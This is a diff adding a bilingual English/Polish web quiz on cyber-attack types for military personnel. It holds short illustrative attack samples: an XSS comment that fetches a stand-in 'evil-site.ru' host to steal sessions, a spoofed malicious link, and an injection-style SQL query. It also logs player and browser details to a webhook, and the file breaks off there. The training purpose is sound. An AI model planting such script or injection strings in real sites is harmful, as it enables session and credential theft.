@@ -1,0 +1,942 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Digital Force Protection Quiz</title>
+  <link rel="stylesheet" href="styles.css">
+  <style>
+    html, body {
+      margin: 0;
+      padding: 0;
+      height: 100%;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    }
+
+    body {
+      background: url('background.jpg') no-repeat center center fixed;
+      background-size: cover;
+      background-attachment: fixed;
+      background-position: center;
+      background-repeat: no-repeat;
+      color: #f8fafc;
+      text-shadow: 1px 1px 2px #000;
+    }
+
+    .cyber-button {
+      background: #38bdf8;
+      border: none;
+      color: #000;
+      padding: 0.75rem 1.25rem;
+      margin: 0.5rem;
+      border-radius: 10px;
+      cursor: pointer;
+      font-size: 1rem;
+      transition: opacity .2s ease, filter .2s ease;
+    }
+    .cyber-button:disabled {
+      cursor: not-allowed;
+      filter: grayscale(0.6);
+      opacity: 0.6;
+    }
+
+    .hidden { display: none; }
+    .scenario { margin-bottom: 1rem; }
+    #answers { margin-bottom: 1rem; }
+
+    .active-lang {
+      border: 2px solid #facc15;
+      background-color: #0ea5e9;
+    }
+
+    .callsign-wrap {
+      margin: 1rem auto;
+      max-width: 720px;
+      background: rgba(0,0,0,.45);
+      padding: 1rem;
+      border: 1px solid rgba(56,189,248,.5);
+      border-radius: 10px;
+      backdrop-filter: blur(3px);
+    }
+    .callsign-wrap label {
+      display: block;
+      margin-bottom: .5rem;
+      font-weight: 600;
+    }
+    #callSign {
+      width: 100%;
+      padding: .65rem .75rem;
+      border-radius: 8px;
+      border: 1px solid rgba(148,163,184,.8);
+      background: rgba(15,23,42,.65);
+      color: #e2e8f0;
+      outline: none;
+    }
+    #callSign:focus {
+      border-color: #38bdf8;
+      box-shadow: 0 0 0 3px rgba(56,189,248,.25);
+    }
+    #callSignError, #callSignErrorUA {
+      color: #fecaca;
+      margin-top: .5rem;
+      font-size: .9rem;
+      display: none;
+    }
+
+    /* Debrief table */
+    .debrief-wrap {
+      margin: 1.25rem auto;
+      max-width: 1100px;
+      background: rgba(0,0,0,.45);
+      padding: 1rem;
+      border: 1px solid rgba(56,189,248,.5);
+      border-radius: 10px;
+      backdrop-filter: blur(3px);
+    }
+    table.debrief {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: .95rem;
+    }
+    table.debrief th, table.debrief td {
+      border: 1px solid rgba(148,163,184,.4);
+      padding: .5rem .6rem;
+      vertical-align: top;
+    }
+    table.debrief th {
+      background: rgba(2,6,23,.55);
+    }
+    .pill {
+      display: inline-block;
+      padding: .12rem .5rem;
+      border-radius: 999px;
+      font-weight: 700;
+      font-size: .8rem;
+    }
+    .ok { background: #22c55e; color: #04210f; }
+    .bad { background: #ef4444; color: #2a0b0b; }
+    .muted { color: #cbd5e1; font-size: .9rem; }
+  </style>
+</head>
+<body>
+
+  <div id="language-toggle" style="text-align:center;margin-top:1rem;">
+    <button class="cyber-button" onclick="switchLanguage('en')">🌐 English</button>
+    <button class="cyber-button" onclick="switchLanguage('ua')">🌐 Polski</button>
+  </div>
+
+  <div id="start-screen">
+    <div class="lang lang-en">
+      <h1>"Protect your data like you protect your weapon."</h1>
+      <p>Welcome to the Digital Force Protection Quiz!</p>
+      <p>You will be presented with 20 scenarios. Select the correct cyber attack for each.</p>
+      <p>Correct on 1st try: 100 pts | 2nd: 50 pts | 3rd: 25 pts</p>
+      <p>Select your avatar:</p>
+      <button class="cyber-button gender-btn" data-gender="male" onclick="setGender('male')">✔️ Male</button>
+      <button class="cyber-button gender-btn" data-gender="female" onclick="setGender('female')">Female</button>
+    </div>
+
+    <div class="lang lang-ua hidden">
+      <h1>"Chroń swoje dane tak, jak chronisz swoją broń."</h1>
+      <p>Witamy w quizie z cyfrowej ochrony sił (DFP)!</p>
+      <p>Otrzymasz 20 scenariuszy. Wybierz poprawny typ ataku cybernetycznego dla każdego z nich.</p>
+      <p>Poprawna odpowiedź za 1. razem: 100 pkt | za 2.: 50 pkt | za 3.: 25 pkt</p>
+      <p>Wybierz swój avatar:</p>
+      <button class="cyber-button gender-btn" data-gender="male" onclick="setGender('male')">✔️ Mężczyzna</button>
+      <button class="cyber-button gender-btn" data-gender="female" onclick="setGender('female')">Kobieta</button>
+    </div>
+
+    <!-- Shared Call Sign + Start -->
+    <div class="callsign-wrap">
+      <label for="callSign" class="lang lang-en">Your call sign (required)</label>
+      <label for="callSign" class="lang lang-ua hidden">Twój znak wywoławczy (wymagany)</label>
+
+      <input id="callSign" type="text" autocomplete="off" maxlength="40" placeholder="e.g., SARMAT">
+      <div id="callSignError" class="lang lang-en">Please enter your call sign.</div>
+      <div id="callSignErrorUA" class="lang lang-ua hidden">Proszę wpisać swój znak wywoławczy.</div>
+
+      <div style="text-align:center;margin-top:.75rem;">
+        <button id="startBtn" class="cyber-button" onclick="startGame()" disabled>I am ready</button>
+      </div>
+    </div>
+  </div>
+
+  <div id="quiz-container" class="hidden">
+    <div id="scenario" class="scenario"></div>
+    <div id="answers"></div>
+    <div id="feedback" class="hidden"></div>
+    <button id="continueBtn" class="cyber-button hidden" onclick="nextQuestion()">CONTINUE</button>
+  </div>
+
+  <div id="final-score" class="hidden"></div>
+
+  <script>
+    // ====== Webhook config ======
+    const WEBHOOK_URL = 'https://script.google.com/macros/s/AKfycbw5c8h-SzdeJe8YWM5xQnINKD-GDYb1j5hQt-3NbmAShlnVVtbbnORg_pi3t-8qJ7LIDA/exec';
+
+    // ===== State =====
+    let currentLang = 'en';
+    let selectedGender = 'male';
+    let currentIndex = 0;
+    let score = 0;
+    let attempts = 0;
+    let callSign = "";
+
+    // Per-question logs for debrief + webhook
+    const answerLog = []; // {index, questionText, correctAnswer, userAnswer, attempts, earned, isCorrect}
+
+    const callSignInput = document.getElementById('callSign');
+    const startBtn = document.getElementById('startBtn');
+
+    // ===== Data =====
+    const attackTypes = {
+      en: [
+        "DoS and DDoS attacks", "MITM attacks", "Phishing attacks", "Whale-phishing attacks", "Spear-phishing attacks",
+        "Ransomware", "Password attacks", "SQL-injection attack", "URL interpretation", "DNS spoofing",
+        "Session hijacking", "Brute force attacks", "Web attacks", "Insider threat", "Trojan horse",
+        "Drive-by attacks", "XSS attacks", "Eavesdropping attacks", "Birthday attack", "Malware attack",
+        "File Infector", "Macro Virus", "Boot Sector Virus", "Polymorphic Virus", "Resident Virus", "Worm"
+      ],
+      ua: [
+        "Ataki DoS i DDoS", "Ataki typu MITM (Man-in-the-Middle)", "Ataki phishingowe", "Ataki whale-phishing (na wysoko postawione osoby)", "Ataki spear-phishing (ukierunkowany phishing)",
+        "Ransomware", "Ataki na hasła", "Atak SQL-injection", "Manipulacja adresem URL", "Podszywanie się pod DNS (DNS spoofing)",
+        "Przejęcie sesji", "Ataki typu brute force", "Ataki webowe", "Zagrożenie wewnętrzne (insider)", "Koń trojański",
+        "Ataki typu drive-by", "Ataki XSS", "Podsłuch (eavesdropping)", "Atak urodzinowy (birthday attack)", "Atak z użyciem złośliwego oprogramowania",
+        "Wirusa plików (File Infector)", "Wirusa makr (Macro Virus)", "Wirusa sektora rozruchowego", "Wirusa polimorficznego", "Wirusa rezydentnego", "Robak (Worm)"
+      ]
+    };
+
+    // === Scenarios with Polish (ua) ===
+    const virusScenarios = [
+      {
+        text: {
+          en: "While inspecting a compromised laptop, you notice that multiple .exe files are abnormally large. Upon analysis, a stealthy payload is found embedded in each one — slowing down operations and triggering random app crashes.",
+          ua: "Podczas analizy zainfekowanego laptopa zauważasz, że wiele plików .exe ma nienaturalnie duży rozmiar. Analiza ujawnia ukryty złośliwy kod w każdym z nich, co spowalnia system i powoduje losowe awarie aplikacji."
+        },
+        answer: {
+          en: "File Infector",
+          ua: "Wirusa plików (File Infector)"
+        },
+        debrief: {
+          en: "This is a file infector — a virus that attaches to executable files and degrades system performance.",
+          ua: "To wirus plików (File Infector) — dołącza się do plików wykonywalnych i obniża wydajność systemu."
+        }
+      },
+      {
+        text: {
+          en: "A field officer opens a Word document titled 'Mission Checklist' from an unverified email. The moment it's opened, scripts run silently in the background — sending data to an unknown server.",
+          ua: "Oficer w terenie otwiera dokument Word o nazwie „Mission Checklist” z niezweryfikowanej wiadomości e-mail. W chwili otwarcia w tle uruchamiają się skrypty, które wysyłają dane na nieznany serwer."
+        },
+        answer: {
+          en: "Macro Virus",
+          ua: "Wirusa makr (Macro Virus)"
+        },
+        debrief: {
+          en: "This is a macro virus — it activates when a document is opened and executes embedded malicious code.",
+          ua: "To wirus makr — aktywuje się po otwarciu dokumentu i wykonuje wbudowany złośliwy kod."
+        }
+      },
+      {
+        text: {
+          en: "After inserting a field USB into a command laptop, the system fails to boot. Diagnostic tools reveal the boot sector has been overwritten by a malicious payload.",
+          ua: "Po podłączeniu polowego pendrive’a do laptopa dowodzenia system przestaje się uruchamiać. Narzędzia diagnostyczne pokazują, że sektor rozruchowy został nadpisany złośliwym kodem."
+        },
+        answer: {
+          en: "Boot Sector Virus",
+          ua: "Wirusa sektora rozruchowego"
+        },
+        debrief: {
+          en: "This is a boot sector virus — it infects the master boot record and can prevent OS startup.",
+          ua: "To wirus sektora rozruchowego — infekuje główny rekord rozruchowy i może uniemożliwić start systemu."
+        }
+      },
+      {
+        text: {
+          en: "Antivirus reports repeatedly catch new variants of the same threat, each with different file signatures. Despite frequent updates, detection fails to catch them in time.",
+          ua: "Raporty antywirusa wielokrotnie wykrywają nowe odmiany tej samej groźby, każdą o innej sygnaturze. Pomimo częstych aktualizacji, system nie nadąża z wykrywaniem."
+        },
+        answer: {
+          en: "Polymorphic Virus",
+          ua: "Wirusa polimorficznego"
+        },
+        debrief: {
+          en: "This is a polymorphic virus — it constantly changes its code to avoid detection.",
+          ua: "To wirus polimorficzny — nieustannie zmienia swój kod, aby uniknąć wykrycia."
+        }
+      },
+      {
+        text: {
+          en: "Even after multiple antivirus scans and file deletions, your system still slows down and programs crash. Logs show re-infections coming from active memory processes.",
+          ua: "Mimo wielu skanów antywirusowych i usuwania plików system wciąż zwalnia, a aplikacje się zawieszają. Logi pokazują ponowne infekcje pochodzące z procesów działających w pamięci RAM."
+        },
+        answer: {
+          en: "Resident Virus",
+          ua: "Wirusa rezydentnego"
+        },
+        debrief: {
+          en: "This is a resident virus — it hides in RAM and re-infects after removal.",
+          ua: "To wirus rezydentny — ukrywa się w pamięci operacyjnej i ponownie infekuje system po usunięciu."
+        }
+      },
+      {
+        text: {
+          en: "Within minutes of connecting to a public network, multiple systems across your unit start showing resource spikes and unauthorized data transfers — no one installed anything.",
+          ua: "W ciągu kilku minut od podłączenia do publicznej sieci wiele systemów w twojej jednostce zaczyna wykazywać skoki użycia zasobów i nieautoryzowane transfery danych — nikt niczego nie instalował."
+        },
+        answer: {
+          en: "Worm",
+          ua: "Robak (Worm)"
+        },
+        debrief: {
+          en: "This is a worm — a self-replicating malware that spreads across networks without human interaction.",
+          ua: "To robak sieciowy — samoreplikujące się złośliwe oprogramowanie, które rozprzestrzenia się bez udziału użytkownika."
+        }
+      },
+      {
+        text: {
+          en: "You’re part of a forward-deployed PSYOP team broadcasting over local frequencies in a contested area. Suddenly, the comms trailer’s uplink drops — the network slows to a crawl. Satellites show no kinetic activity, and the equipment isn’t damaged. But nothing’s getting through. It’s like the internet has hit a wall.",
+          ua: "Jesteś częścią wysuniętego zespołu PSYOP nadającego na lokalnych częstotliwościach w rejonie walk. Nagle łącze wozu łączności przestaje działać — sieć zwalnia praktycznie do zera. Satelity nie wykazują żadnej aktywności kinetycznej, sprzęt nie jest uszkodzony. Ale nic nie przechodzi. Jakby internet uderzył w ścianę."
+        },
+        answer: {
+          en: "DoS and DDoS attacks",
+          ua: "Ataki DoS i DDoS"
+        },
+        debrief: {
+          en: "This isn’t a glitch — it’s a DDoS attack. Multiple systems flooding your network to overwhelm and isolate you.",
+          ua: "To nie awaria, tylko atak DDoS — wiele systemów zalewa twoją sieć ruchem, aby ją sparaliżować i odizolować."
+        }
+      },
+      {
+        text: {
+          en: "While coordinating with an allied unit over unsecured Wi-Fi at a local FOB café, strange errors begin popping up. A teammate notices their GPS app shows a wrong location, and encrypted chats suddenly disconnect. You notice a laptop nearby — unmarked, antenna connected, eyes flicking between screens.",
+          ua: "Podczas koordynacji z sojuszniczą jednostką przez niezabezpieczone Wi-Fi w kawiarni przy FOB zaczynają pojawiać się dziwne błędy. Ktoś z zespołu zauważa, że jego aplikacja GPS pokazuje błędną lokalizację, a zaszyfrowane czaty nagle się rozłączają. Zauważasz w pobliżu nieoznaczony laptop z podłączoną anteną, a jego użytkownik nerwowo śledzi kilka ekranów."
+        },
+        answer: {
+          en: "MITM attacks",
+          ua: "Ataki typu MITM (Man-in-the-Middle)"
+        },
+        debrief: {
+          en: "An attacker inserted themselves into your communication — classic MITM.",
+          ua: "Atakujący wpiął się w waszą komunikację — klasyczny atak Man-in-the-Middle."
+        }
+      },
+      {
+        text: {
+          en: "You receive an email from “Col. J. Matthews” with the subject: “URGENT: Mission Brief Revision”. It’s flagged high priority and contains a PDF attachment. You’re just about to open it when you remember — you’re not even assigned to Matthews’ unit. And the formatting in the email feels… off.",
+          ua: "Otrzymujesz e-mail od „Col. J. Matthews” z tematem: „PILNE: korekta briefingu misji”. Wiadomość ma najwyższy priorytet i zawiera załącznik PDF. Już masz go otworzyć, gdy przypominasz sobie, że w ogóle nie służysz w jednostce Matthewsa. Formatowanie e-maila też wydaje się podejrzane."
+        },
+        answer: {
+          en: "Phishing attacks",
+          ua: "Ataki phishingowe"
+        },
+        debrief: {
+          en: "Impersonation to trick you into opening malware — a phishing attack.",
+          ua: "Podszywanie się pod zaufaną osobę, aby skłonić cię do otwarcia złośliwego pliku — typowy phishing."
+        }
+      },
+      {
+        text: {
+          en: "Cybercom alerts you: A high-level officer's inbox was compromised after they clicked on a forged document titled “NATO Briefing - Top Secret.” It turns out the email bypassed multiple filters due to its clean formatting, realistic metadata, and insider tone. It wasn’t random — it was tailored.",
+          ua: "Cybercom informuje: skrzynka e-mail wysokiego rangą oficera została skompromitowana po otwarciu sfałszowanego dokumentu „NATO Briefing – Top Secret”. Wiadomość przeszła przez kilka filtrów dzięki perfekcyjnemu formatowaniu, realistycznym metadanym i językowi przypominającemu wewnętrzną korespondencję. To nie był przypadek — atak został starannie dopasowany do celu."
+        },
+        answer: {
+          en: "Whale-phishing attacks",
+          ua: "Ataki whale-phishing (na wysoko postawione osoby)"
+        },
+        debrief: {
+          en: "This was a whale-phishing attack — targeting leadership using sophisticated impersonation.",
+          ua: "To atak whale-phishing — celowany w kadrę dowódczą z użyciem bardzo wiarygodnego podszycia się."
+        }
+      },
+      {
+        text: {
+          en: "An analyst receives an email with perfect grammar, correct call signs, and an attached “daily SIGINT digest.” But it came from a personal Gmail address. The analyst downloads the file. A week later, logs show unauthorized data access from a foreign IP. The attacker knew exactly who to target — and how.",
+          ua: "Analityk otrzymuje e-mail z idealną gramatyką, poprawnymi znakami wywoławczymi i załączonym „codziennym raportem SIGINT”. Wiadomość jednak pochodzi z prywatnego adresu Gmail. Analityk pobiera plik. Tydzień później logi pokazują nieautoryzowany dostęp do danych z zagranicznego adresu IP. Atakujący dokładnie wiedział, kogo i w jaki sposób zaatakować."
+        },
+        answer: {
+          en: "Spear-phishing attacks",
+          ua: "Ataki spear-phishing (ukierunkowany phishing)"
+        },
+        debrief: {
+          en: "This was spear-phishing — highly tailored, identity-based deception.",
+          ua: "To spear-phishing — silnie spersonalizowane oszustwo oparte na znajomości tożsamości ofiary."
+        }
+      },
+      {
+        text: {
+          en: "You’re tasked with extracting intel from a captured laptop found in a safehouse. As soon as you plug it into the secure analysis terminal, the screen flashes red: “Your files have been encrypted. Pay 3 BTC to unlock.” The ops plan you were decrypting? Gone — locked behind digital bars.",
+          ua: "Masz wydobyć informacje z przejętego laptopa znalezionego w konspiracyjnej kryjówce. W chwili podłączenia go do bezpiecznego terminala analitycznego ekran nagle świeci na czerwono: „Twoje pliki zostały zaszyfrowane. Zapłać 3 BTC, aby je odblokować”. Plan operacyjny, nad którym pracowałeś? Zablokowany za cyfrowymi kratami."
+        },
+        answer: {
+          en: "Ransomware",
+          ua: "Ransomware"
+        },
+        debrief: {
+          en: "This is ransomware — a data lockdown followed by an extortion demand.",
+          ua: "To ransomware — blokada danych połączona z żądaniem okupu."
+        }
+      },
+      {
+        text: {
+          en: "The 82nd Brigade's shared network account just locked out after five failed login attempts. An hour later, someone logged in using the correct credentials — but from an unregistered IP in a foreign country. You check the logs and see thousands of failed attempts across the week — someone’s been hammering the gate.",
+          ua: "Wspólne konto sieciowe 82. Brygady zostaje zablokowane po pięciu nieudanych próbach logowania. Godzinę później ktoś loguje się poprawnymi danymi, ale z niezarejestrowanego adresu IP w innym kraju. W logach widzisz tysiące nieudanych prób w ostatnim tygodniu — ktoś systematycznie szturmował bramę."
+        },
+        answer: {
+          en: "Password attacks",
+          ua: "Ataki na hasła"
+        },
+        debrief: {
+          en: "This was a password brute attack — successful due to weak credentials.",
+          ua: "To atak na hasła metodą brutalnej siły — zakończony powodzeniem z powodu słabych danych logowania."
+        }
+      },
+      {
+        text: {
+          en: "Your cyber recon team audits a contractor’s internal database used for storing incident reports. A junior specialist types the following into a search bar: 'SELECT * FROM users WHERE 1=1' Suddenly, rows of usernames, passwords, and classified notes pour out. It wasn’t supposed to happen.",
+          ua: "Twój zespół cyber-rozpoznania audytuje wewnętrzną bazę danych podwykonawcy, w której przechowywane są raporty z incydentów. Młodszy specjalista wpisuje w polu wyszukiwania: „SELECT * FROM users WHERE 1=1”. Nagle na ekranie pojawiają się dziesiątki rekordów z nazwami użytkowników, hasłami i tajnymi notatkami. To nie powinno być możliwe."
+        },
+        answer: {
+          en: "SQL-injection attack",
+          ua: "Atak SQL-injection"
+        },
+        debrief: {
+          en: "SQL injection allows attackers to manipulate databases via unsanitized input.",
+          ua: "SQL-injection umożliwia atakującemu manipulowanie bazą danych poprzez niezabezpieczone pola wejściowe."
+        }
+      },
+      {
+        text: {
+          en: 'You receive an internal-looking link from an intelligence partner: <span class="spoof-link" data-real="http://malicious-domain.ru/phish/briefing.html">http://intranet.mil-access.net/briefing.html</span>. It looks normal… but hovering over it reveals the true destination. Just subtle enough to fool a tired operator under pressure.',
+          ua: 'Otrzymujesz od partnera wywiadowczego link, który wygląda jak wewnętrzny: <span class="spoof-link" data-real="http://malicious-domain.ru/phish/briefing.html">http://intranet.mil-access.net/briefing.html</span>. Na pierwszy rzut oka wszystko jest normalne… ale po najechaniu kursorem pojawia się prawdziwy adres docelowy. Różnica jest na tyle subtelna, że łatwo może oszukać zmęczonego operatora pod presją.'
+        },
+        answer: {
+          en: "URL interpretation",
+          ua: "Manipulacja adresem URL"
+        },
+        debrief: {
+          en: "This is a spoofed link — designed to look familiar but redirect maliciously.",
+          ua: "To spreparowany link — wygląda znajomo, ale przekierowuje w złośliwe miejsce."
+        }
+      },
+      {
+        text: {
+          en: "You're deployed with a SIGINT unit and attempt to access secure.defense.local to retrieve encrypted briefings. But the site loads a strange version — odd font, slightly altered design. Seconds later, your browser warns of a certificate error. Your DNS queries were redirected.",
+          ua: "Służysz w jednostce SIGINT i próbujesz uzyskać dostęp do secure.defense.local, aby pobrać zaszyfrowane briefingi. Strona ładuje się jednak w dziwnej wersji — inna czcionka, delikatnie zmieniona szata graficzna. Po chwili przeglądarka ostrzega o błędzie certyfikatu. Twoje zapytania DNS zostały przekierowane."
+        },
+        answer: {
+          en: "DNS spoofing",
+          ua: "Podszywanie się pod DNS (DNS spoofing)"
+        },
+        debrief: {
+          en: "This is DNS spoofing — the attacker rerouted your DNS queries.",
+          ua: "To DNS spoofing — atakujący przekierował twoje zapytania DNS na fałszywy serwer."
+        }
+      },
+      {
+        text: {
+          en: "An intelligence analyst logs into a secure dashboard from a remote OP, but forgets to log out when stepping away. Minutes later, another user appears in the system, pulling classified records under the analyst's credentials — but the analyst never returned.",
+          ua: "Analityk wywiadu loguje się do zabezpieczonego panelu zdalnego stanowiska obserwacyjnego, ale zapomina się wylogować, gdy odchodzi. Kilka minut później w systemie pojawia się inny użytkownik, który pobiera materiały tajne, korzystając z danych logowania analityka — chociaż ten w ogóle nie wrócił do konsoli."
+        },
+        answer: {
+          en: "Session hijacking",
+          ua: "Przejęcie sesji"
+        },
+        debrief: {
+          en: "This is session hijacking — stealing the session token to impersonate.",
+          ua: "To przejęcie sesji — wykorzystanie identyfikatora sesji do podszycia się pod użytkownika."
+        }
+      },
+      {
+        text: {
+          en: "A Red Team operator simulating an adversary launches a test on your unit’s intranet portal. Within minutes, their script tries over 50,000 password combinations. Eventually, one sticks: “Panther123”. Access granted.",
+          ua: "Operator Red Team, symulując działania przeciwnika, uruchamia test na portalu intranetowym twojej jednostki. W ciągu kilku minut jego skrypt próbuje ponad 50 000 kombinacji haseł. W końcu jedno z nich działa: „Panther123”. Dostęp przyznany."
+        },
+        answer: {
+          en: "Brute force attacks",
+          ua: "Ataki typu brute force"
+        },
+        debrief: {
+          en: "Brute force relies on volume — weak passwords fall fast.",
+          ua: "Brute force opiera się na masowym zgadywaniu — słabe hasła padają bardzo szybko."
+        }
+      },
+      {
+        text: {
+          en: "A junior soldier opens a website titled “UN Field Safety Guidelines” from a shared drive. The page looks legit — but behind it, a hidden script auto-executes in the browser. Now their browser starts making silent calls to an unknown domain. No download needed. No prompt shown.",
+          ua: "Młody żołnierz otwiera stronę internetową „UN Field Safety Guidelines” z katalogu współdzielonego. Strona wygląda wiarygodnie — ale w jej kodzie ukryty jest skrypt, który automatycznie uruchamia się w przeglądarce. Od tej chwili przeglądarka potajemnie łączy się z nieznaną domeną. Bez pobierania plików i bez żadnego komunikatu."
+        },
+        answer: {
+          en: "Web attacks",
+          ua: "Ataki webowe"
+        },
+        debrief: {
+          en: "This was likely XSS or drive-by malware from a trusted-looking site.",
+          ua: "To prawdopodobnie XSS lub atak drive-by z pozornie zaufanej strony."
+        }
+      },
+      {
+        text: {
+          en: "A high-clearance technician begins acting strangely. Logs show they accessed troves of data outside their operational scope. When questioned, they claim it was for 'backup purposes' — but further review reveals some of that data was copied to a USB drive and removed from the facility.",
+          ua: "Technik z wysokim poziomem uprawnień zaczyna zachowywać się podejrzanie. Logi pokazują, że uzyskał dostęp do dużej ilości danych wykraczających poza jego zakres obowiązków. Na pytanie, po co to zrobił, odpowiada, że „do kopii zapasowej” — jednak dalsza analiza ujawnia, że część tych danych została skopiowana na pendrive’a i wyniesiona poza obiekt."
+        },
+        answer: {
+          en: "Insider threat",
+          ua: "Zagrożenie wewnętrzne (insider)"
+        },
+        debrief: {
+          en: "This is an insider threat — when internal actors violate trust.",
+          ua: "To zagrożenie wewnętrzne — pracownik z dostępem nadużywa zaufania i uprawnień."
+        }
+      },
+      {
+        text: {
+          en: "Your unit receives a USB stick from a local vendor — labeled “Translation Tool for Field Use.” It even includes a NATO logo. Upon plugging it in, the tool appears functional, but hidden in the background it starts connecting to remote servers and creating new processes in your task manager.",
+          ua: "Twoja jednostka otrzymuje pendrive od lokalnego dostawcy, opisany jako „Translation Tool for Field Use”. Na obudowie widnieje nawet logo NATO. Po podłączeniu urządzenie działa jak zwykły program tłumaczący, ale w tle zaczyna łączyć się z odległymi serwerami i tworzyć nowe procesy w menedżerze zadań."
+        },
+        answer: {
+          en: "Trojan horse",
+          ua: "Koń trojański"
+        },
+        debrief: {
+          en: "This is a Trojan — disguised as helpful software, but malicious.",
+          ua: "To koń trojański — oprogramowanie udające użyteczne narzędzie, a w rzeczywistości działające złośliwie."
+        }
+      },
+      {
+        text: {
+          en: "During a joint patrol debrief, one of your team members connects to an external news site to verify a breaking report. They don’t download anything — just visit the page. Minutes later, antivirus software lights up with alerts. A hidden script installed spyware silently in the background.",
+          ua: "Podczas odprawy po wspólnym patrolu jeden z członków zespołu łączy się z zewnętrzną stroną informacyjną, aby potwierdzić pilną wiadomość. Niczego nie pobiera — tylko otwiera stronę. Kilka minut później antywirus zgłasza serię alarmów. Ukryty skrypt po cichu zainstalował oprogramowanie szpiegujące."
+        },
+        answer: {
+          en: "Drive-by attacks",
+          ua: "Ataki typu drive-by"
+        },
+        debrief: {
+          en: "This is a drive-by attack — no click needed, just exposure.",
+          ua: "To atak drive-by — wystarczy samo wejście na stronę, bez pobierania plików."
+        }
+      },
+      {
+        text: {
+          en: "You notice a suspicious van parked outside your compound for several hours. Meanwhile, encrypted chats between command and your team show strange lag — and occasional dropped messages. SIGINT confirms: radio emissions from the van match passive packet-capturing equipment.",
+          ua: "Zauważasz podejrzany furgon stojący od kilku godzin przed ogrodzeniem waszej bazy. W tym samym czasie zaszyfrowane czaty między dowództwem a waszym zespołem zaczynają lagować, a wiadomości sporadycznie znikają. SIGINT potwierdza: emisje radiowe z furgonu odpowiadają sprzętowi do pasywnego przechwytywania pakietów."
+        },
+        answer: {
+          en: "Eavesdropping attacks",
+          ua: "Podsłuch (eavesdropping)"
+        },
+        debrief: {
+          en: "This is an eavesdropping attack — intercepting communications silently.",
+          ua: "To atak typu eavesdropping — ciche przechwytywanie komunikacji."
+        }
+      },
+      {
+        text: {
+          en: "A cryptography lab simulates a password hashing function under stress. A researcher runs a collision test and suddenly — two different strings produce the same hash. The system flashes red: “Collision Found — Authentication Bypassed”. The lab goes silent.",
+          ua: "Laboratorium kryptograficzne testuje funkcję skrótu haseł pod dużym obciążeniem. Badacz uruchamia test kolizji i nagle dwa różne ciągi znaków generują identyczny hash. System wyświetla na czerwono: „Znaleziono kolizję — uwierzytelnianie ominięte”. W laboratorium zapada cisza."
+        },
+        answer: {
+          en: "Birthday attack",
+          ua: "Atak urodzinowy (birthday attack)"
+        },
+        debrief: {
+          en: "This is a birthday attack — exploiting hash collisions.",
+          ua: "To atak urodzinowy — wykorzystanie kolizji funkcji skrótu."
+        }
+      },
+      {
+        text: {
+          en: "A field laptop begins behaving strangely after a video file is opened from an external drive. Pop-ups appear, network traffic spikes, and antivirus fails to start. A hidden payload was buried inside the file and activated as soon as it played.",
+          ua: "Laptop w terenie zaczyna zachowywać się dziwnie po otwarciu pliku wideo z zewnętrznego nośnika. Pojawiają się wyskakujące okna, ruch sieciowy gwałtownie rośnie, a antywirus przestaje się uruchamiać. W pliku zaszyty był ukryty ładunek, który aktywował się po odtworzeniu."
+        },
+        answer: {
+          en: "Malware attack",
+          ua: "Atak z użyciem złośliwego oprogramowania"
+        },
+        debrief: {
+          en: "This is a general malware attack — using a file as a delivery vehicle.",
+          ua: "To ogólny atak z wykorzystaniem złośliwego oprogramowania — plik wideo posłużył jako nośnik infekcji."
+        }
+      },
+      {
+        text: {
+          en: "A secure logistics portal receives an anonymous comment on its feedback page: <code>&lt;script&gt;fetch('http://evil-site.ru/steal')...&lt;/script&gt;</code> Suddenly, user sessions start getting hijacked and credentials stolen. The comment section wasn’t supposed to run code — but it did.",
+          ua: "Zabezpieczony portal logistyczny otrzymuje anonimowy komentarz na stronie opinii: <code>&lt;script&gt;fetch('http://evil-site.ru/steal')...&lt;/script&gt;</code>. Nagle sesje użytkowników zaczynają być przejmowane, a dane logowania — kradzione. Pole komentarza nie miało wykonywać żadnego kodu, a jednak tak się stało."
+        },
+        answer: {
+          en: "XSS attacks",
+          ua: "Ataki XSS"
+        },
+        debrief: {
+          en: "Classic XSS — code injection into user-facing web content.",
+          ua: "Klasyczny XSS — wstrzyknięcie skryptu do treści widocznej dla użytkownika."
+        }
+      }
+    ];
+    let scenarios = [...virusScenarios];
+
+    // ===== Dev-tools/Right-click blocking =====
+    document.addEventListener('contextmenu', e => e.preventDefault());
+    document.addEventListener('keydown', event => {
+      if (event.key === 'F12' || (event.ctrlKey && (event.key === 'U' || (event.shiftKey && ['I','J','C','K'].includes(event.key))))) {
+        event.preventDefault();
+      }
+    });
+
+    // ===== Helpers =====
+    function setGender(gender) {
+      selectedGender = gender;
+      const labels = {
+        en: { male: "Male", female: "Female" },
+        ua: { male: "Mężczyzna", female: "Kobieta" }
+      };
+      const langLabels = labels[currentLang];
+      document.querySelectorAll(".gender-btn").forEach(btn => {
+        const g = btn.getAttribute("data-gender");
+        btn.innerText = gender === g ? `✔️ ${langLabels[g]}` : langLabels[g];
+      });
+    }
+
+    function shuffleScenarios(array) {
+      for (let i = array.length - 1; i > 0; i--) {
+        const j = Math.floor(Math.random() * (i + 1));
+        [array[i], array[j]] = [array[j], array[i]];
+      }
+    }
+
+    function validCallSign(value) {
+      const v = (value || "").trim();
+      return v.length >= 2;
+    }
+
+    function syncStartButton() {
+      const ok = validCallSign(callSignInput.value);
+      startBtn.disabled = !ok;
+    }
+
+    function showCallSignErrors(show) {
+      const enErr = document.getElementById('callSignError');
+      const uaErr = document.getElementById('callSignErrorUA');
+      if (currentLang === 'en') {
+        enErr.style.display = show ? 'block' : 'none';
+        uaErr.style.display = 'none';
+      } else {
+        uaErr.style.display = show ? 'block' : 'none';
+        enErr.style.display = 'none';
+      }
+    }
+
+    function setCallsignPlaceholder() {
+      callSignInput.placeholder = currentLang === 'en' ? 'e.g., SARMAT' : 'np. SARMAT';
+      startBtn.textContent   = currentLang === 'en' ? 'I am ready' : 'Jestem gotowy';
+      document.getElementById('continueBtn').textContent = currentLang === 'en' ? 'CONTINUE' : 'DALEJ';
+    }
+
+    function nowISO(){ return new Date().toISOString(); }
+    function getClientMeta() {
+      return {
+        userAgent: navigator.userAgent || '',
+        language: navigator.language || '',
+        platform: navigator.platform || '',
+        screen: `${window.screen?.width || 0}x${window.screen?.height || 0}`,
+        tzOffsetMin: new Date().getTimezoneOffset()
+      };
+    }
+    function postToWebhook(payload) {
+      try {
+        return fetch(WEBHOOK_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'text/plain;charset=utf-8' },
